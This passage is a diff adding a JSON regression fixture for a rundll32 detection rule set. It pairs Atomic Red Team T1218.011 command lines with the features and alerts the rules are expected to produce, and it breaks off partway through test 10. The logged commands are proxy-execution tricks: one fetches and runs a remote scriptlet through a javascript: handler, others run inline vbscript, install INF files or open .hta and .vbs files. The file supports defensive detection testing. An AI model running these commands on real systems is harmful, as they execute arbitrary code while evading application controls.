@@ -1,0 +1,1138 @@
+{
+  "before_sha256": "2294baed5a860384ae278d292706af316caa10e9758efeee3db421a4660cf93a",
+  "cases": [
+    {
+      "test_number": 1,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.011/src/T1218.011.sct\").Exec();window.close();",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.011/src/T1218.011.sct\").Exec();window.close();",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": true,
+          "inline_script": true,
+          "target_path": null,
+          "target_path_class": "unknown",
+          "rundll_export_style": "unknown",
+          "rundll_module_name": null,
+          "rundll_export_name": null,
+          "rundll_export_arguments": null,
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": null,
+          "rundll_handler_target": null,
+          "rundll_handler_target_path_class": "unknown",
+          "rundll_handler_target_extension": null,
+          "rundll_handler_target_parse_status": "not_applicable",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R1",
+            "level": "medium",
+            "match_reason": "inline script protocol",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.011/src/T1218.011.sct\").Exec();window.close();",
+              "target_path": null,
+              "target_path_class": "unknown",
+              "export_style": "unknown",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 2,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32 vbscript:\"\\..\\mshtml,RunHTMLApplication \"+String(CreateObject(\"WScript.Shell\").Run(\"calc.exe\"),0)",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32 vbscript:\"\\..\\mshtml,RunHTMLApplication \"+String(CreateObject(\"WScript.Shell\").Run(\"calc.exe\"),0)",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": true,
+          "target_path": null,
+          "target_path_class": "unknown",
+          "rundll_export_style": "unknown",
+          "rundll_module_name": null,
+          "rundll_export_name": null,
+          "rundll_export_arguments": null,
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": null,
+          "rundll_handler_target": null,
+          "rundll_handler_target_path_class": "unknown",
+          "rundll_handler_target_extension": null,
+          "rundll_handler_target_parse_status": "not_applicable",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R1",
+            "level": "medium",
+            "match_reason": "inline script protocol",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32 vbscript:\"\\..\\mshtml,RunHTMLApplication \"+String(CreateObject(\"WScript.Shell\").Run(\"calc.exe\"),0)",
+              "target_path": null,
+              "target_path_class": "unknown",
+              "export_style": "unknown",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 3,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32 vbscript:\"\\..\\mshtml,#135 \"+String(CreateObject(\"WScript.Shell\").Run(\"calc.exe\"),0)",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32 vbscript:\"\\..\\mshtml,#135 \"+String(CreateObject(\"WScript.Shell\").Run(\"calc.exe\"),0)",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": true,
+          "target_path": null,
+          "target_path_class": "unknown",
+          "rundll_export_style": "unknown",
+          "rundll_module_name": null,
+          "rundll_export_name": null,
+          "rundll_export_arguments": null,
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": null,
+          "rundll_handler_target": null,
+          "rundll_handler_target_path_class": "unknown",
+          "rundll_handler_target_extension": null,
+          "rundll_handler_target_parse_status": "not_applicable",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R1",
+            "level": "medium",
+            "match_reason": "inline script protocol",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32 vbscript:\"\\..\\mshtml,#135 \"+String(CreateObject(\"WScript.Shell\").Run(\"calc.exe\"),0)",
+              "target_path": null,
+              "target_path_class": "unknown",
+              "export_style": "unknown",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 4,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe advpack.dll,LaunchINFSection \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe advpack.dll,LaunchINFSection \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "advpack.dll",
+          "target_path_class": "other",
+          "rundll_export_style": "named",
+          "rundll_module_name": "advpack.dll",
+          "rundll_export_name": "LaunchINFSection",
+          "rundll_export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": "inf",
+          "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf",
+          "rundll_handler_target_path_class": "user_writable",
+          "rundll_handler_target_extension": ".inf",
+          "rundll_handler_target_parse_status": "parsed",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R4",
+            "level": "medium",
+            "match_reason": "rundll32 gọi API cài INF với target INF",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe advpack.dll,LaunchINFSection \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+              "module_path": "advpack.dll",
+              "module_name": "advpack.dll",
+              "export_name": "LaunchINFSection",
+              "export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+              "handler_kind": "inf",
+              "handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf",
+              "handler_target_path_class": "user_writable",
+              "handler_target_extension": ".inf",
+              "target_parse_status": "parsed",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 5,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe ieadvpack.dll,LaunchINFSection \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe ieadvpack.dll,LaunchINFSection \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "ieadvpack.dll",
+          "target_path_class": "other",
+          "rundll_export_style": "named",
+          "rundll_module_name": "ieadvpack.dll",
+          "rundll_export_name": "LaunchINFSection",
+          "rundll_export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": "inf",
+          "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf",
+          "rundll_handler_target_path_class": "user_writable",
+          "rundll_handler_target_extension": ".inf",
+          "rundll_handler_target_parse_status": "parsed",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R4",
+            "level": "medium",
+            "match_reason": "rundll32 gọi API cài INF với target INF",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe ieadvpack.dll,LaunchINFSection \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+              "module_path": "ieadvpack.dll",
+              "module_name": "ieadvpack.dll",
+              "export_name": "LaunchINFSection",
+              "export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+              "handler_kind": "inf",
+              "handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf",
+              "handler_target_path_class": "user_writable",
+              "handler_target_extension": ".inf",
+              "target_parse_status": "parsed",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 6,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe syssetup.dll,SetupInfObjectInstallAction DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe syssetup.dll,SetupInfObjectInstallAction DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "syssetup.dll",
+          "target_path_class": "other",
+          "rundll_export_style": "named",
+          "rundll_module_name": "syssetup.dll",
+          "rundll_export_name": "SetupInfObjectInstallAction",
+          "rundll_export_arguments": "DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": "inf",
+          "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf",
+          "rundll_handler_target_path_class": "user_writable",
+          "rundll_handler_target_extension": ".inf",
+          "rundll_handler_target_parse_status": "parsed",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R4",
+            "level": "medium",
+            "match_reason": "rundll32 gọi API cài INF với target INF",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe syssetup.dll,SetupInfObjectInstallAction DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+              "module_path": "syssetup.dll",
+              "module_name": "syssetup.dll",
+              "export_name": "SetupInfObjectInstallAction",
+              "export_arguments": "DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+              "handler_kind": "inf",
+              "handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf",
+              "handler_target_path_class": "user_writable",
+              "handler_target_extension": ".inf",
+              "target_parse_status": "parsed",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 7,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe setupapi.dll,InstallHinfSection DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe setupapi.dll,InstallHinfSection DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "setupapi.dll",
+          "target_path_class": "other",
+          "rundll_export_style": "named",
+          "rundll_module_name": "setupapi.dll",
+          "rundll_export_name": "InstallHinfSection",
+          "rundll_export_arguments": "DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": "inf",
+          "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf",
+          "rundll_handler_target_path_class": "user_writable",
+          "rundll_handler_target_extension": ".inf",
+          "rundll_handler_target_parse_status": "parsed",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R4",
+            "level": "medium",
+            "match_reason": "rundll32 gọi API cài INF với target INF",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe setupapi.dll,InstallHinfSection DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+              "module_path": "setupapi.dll",
+              "module_name": "setupapi.dll",
+              "export_name": "InstallHinfSection",
+              "export_arguments": "DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+              "handler_kind": "inf",
+              "handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf",
+              "handler_target_path_class": "user_writable",
+              "handler_target_extension": ".inf",
+              "target_parse_status": "parsed",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 8,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe url.dll,OpenURL \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\index.hta\"",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe url.dll,OpenURL \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\index.hta\"",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "url.dll",
+          "target_path_class": "other",
+          "rundll_export_style": "named",
+          "rundll_module_name": "url.dll",
+          "rundll_export_name": "OpenURL",
+          "rundll_export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\index.hta\"",
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": "file",
+          "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\index.hta",
+          "rundll_handler_target_path_class": "user_writable",
+          "rundll_handler_target_extension": ".hta",
+          "rundll_handler_target_parse_status": "parsed",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R5",
+            "level": "medium",
+            "match_reason": "rundll32 dùng URL handler mở script hoặc executable cục bộ",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe url.dll,OpenURL \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\index.hta\"",
+              "module_path": "url.dll",
+              "module_name": "url.dll",
+              "export_name": "OpenURL",
+              "export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\index.hta\"",
+              "handler_kind": "file",
+              "handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\index.hta",
+              "handler_target_path_class": "user_writable",
+              "handler_target_extension": ".hta",
+              "target_parse_status": "parsed",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 8,
+      "subcase": 2,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe URL.dll,FileProtocolHandler \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\akteullen.vbs\"",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe URL.dll,FileProtocolHandler \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\akteullen.vbs\"",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "URL.dll",
+          "target_path_class": "other",
+          "rundll_export_style": "named",
+          "rundll_module_name": "url.dll",
+          "rundll_export_name": "FileProtocolHandler",
+          "rundll_export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\akteullen.vbs\"",
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": "file",
+          "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\akteullen.vbs",
+          "rundll_handler_target_path_class": "user_writable",
+          "rundll_handler_target_extension": ".vbs",
+          "rundll_handler_target_parse_status": "parsed",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R5",
+            "level": "medium",
+            "match_reason": "rundll32 dùng URL handler mở script hoặc executable cục bộ",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe URL.dll,FileProtocolHandler \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\akteullen.vbs\"",
+              "module_path": "URL.dll",
+              "module_name": "url.dll",
+              "export_name": "FileProtocolHandler",
+              "export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\akteullen.vbs\"",
+              "handler_kind": "file",
+              "handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\akteullen.vbs",
+              "handler_target_path_class": "user_writable",
+              "handler_target_extension": ".vbs",
+              "target_parse_status": "parsed",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 9,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe pcwutl.dll,LaunchApplication C:\\Windows\\System32\\notepad.exe",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe pcwutl.dll,LaunchApplication C:\\Windows\\System32\\notepad.exe",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "pcwutl.dll",
+          "target_path_class": "other",
+          "rundll_export_style": "named",
+          "rundll_module_name": "pcwutl.dll",
+          "rundll_export_name": "LaunchApplication",
+          "rundll_export_arguments": "C:\\Windows\\System32\\notepad.exe",
+          "rundll_proxy_target": "C:\\Windows\\System32\\notepad.exe",
+          "rundll_proxy_target_path_class": "windows",
+          "rundll_proxy_target_parse_status": "parsed",
+          "rundll_handler_kind": null,
+          "rundll_handler_target": null,
+          "rundll_handler_target_path_class": "unknown",
+          "rundll_handler_target_extension": null,
+          "rundll_handler_target_parse_status": "not_applicable",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R3",
+            "level": "medium",
+            "match_reason": "rundll32 dùng export proxy để mở chương trình",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe pcwutl.dll,LaunchApplication C:\\Windows\\System32\\notepad.exe",
+              "module_name": "pcwutl.dll",
+              "module_path": "pcwutl.dll",
+              "export_name": "LaunchApplication",
+              "export_arguments": "C:\\Windows\\System32\\notepad.exe",
+              "proxy_target": "C:\\Windows\\System32\\notepad.exe",
+              "proxy_target_path_class": "windows",
+              "target_parse_status": "parsed",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 10,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe C:\\Users\\Student\\Downloads\\calc.png, StartW",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
